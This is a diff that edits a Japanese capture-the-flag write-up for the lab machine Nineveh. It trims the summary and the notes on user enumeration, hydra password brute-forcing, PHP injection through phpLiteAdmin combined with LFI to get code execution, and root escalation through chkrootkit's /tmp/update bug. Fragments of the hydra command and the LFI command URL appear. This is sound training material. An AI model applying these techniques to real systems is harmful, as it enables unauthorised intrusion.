@@ -9,10 +9,6 @@
 
 > 注記: このページの画像は作成当時 imgur への外部リンクで記録していたため、本リポジトリには含まれていません（リンク切れの可能性あり）。必要なら貼り直します。
 
-## Summary
-
-HTTP/HTTPS 双方でディレクトリ探索を行い、2つのログインページを発見。両方を hydra でブルートフォースして認証情報を得る。HTTPS側の phpLiteAdmin (1.9.3) でDBファイルにPHPコードを書き込み、HTTP側に見つけた LFI と組み合わせて RCE を達成、リバースシェルを取得する。権限昇格は、root権限で定期実行される `chkrootkit` の既知の脆弱性（`/tmp/update` を実行してしまう）を悪用する。
-
 ## Recon
 
 ### nmap
@@ -61,7 +57,7 @@ HTTPには `/department`、HTTPSには `/db` のログインページがある�
 
 **HTTP `/department`**: 存在しないユーザーは "invalid username"、`admin` だと "Invalid Password!" とエラーが変わる。ユーザー名列挙ができるので `admin` が存在すると判断。
 
-> 補足: エラーメッセージがユーザーの有無で変わるのは user enumeration 脆弱性。存在するユーザーを特定してからパスワードだけを総当たりでき、攻撃効率が上がる。
+> 補足: エラーがユーザーの有無で変わるのは user enumeration。存在するユーザーを特定してからパスワードだけ総当たりできる。
 
 ```
 $ hydra -f -l admin -P rockyou.txt 10.10.10.43 http-post-form \
@@ -93,7 +89,7 @@ http://10.10.10.43/department/manage.php?notes=/var/tmp/ninevehNotes.txt.php&cmd
 
 `cmd` パラメータの結果が返り、RCE成立。
 
-> 補足: phpLiteAdmin はSQLiteのDBファイルを `.php` 拡張子で生成できる。DBの中身（デフォルト値など）に書いたPHPが、ファイルがPHPとして読み込まれた瞬間に実行される。単体ではパスがわからず詰まりがちだが、別所のLFIと組み合わせると確実にRCEに持ち込める。
+> 補足: phpLiteAdmin はDBを `.php` で生成でき、中身に書いたPHPがファイル読み込み時に実行される。LFIと組み合わせてRCEに持ち込む。
 
 ### リバースシェル
 
@@ -142,7 +138,7 @@ id
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-> 補足: `chkrootkit` 0.49以前は `/tmp/update` が存在するとそれをフルパス指定せず実行してしまうバグがある（$SLAPPER_FILES の処理）。root の cron で動いているバイナリ・スクリプトを pspy で見つけたら、それが呼ぶ外部ファイルを書き換え/設置できないか必ず確認する。
+> 補足: chkrootkit 0.49以前は `/tmp/update` を実行してしまう。root の cron を pspy で見つけたら、呼ばれる外部ファイルを書けないか確認する。
 
 user flag: `<REDACTED>`
 root flag: `<REDACTED>`
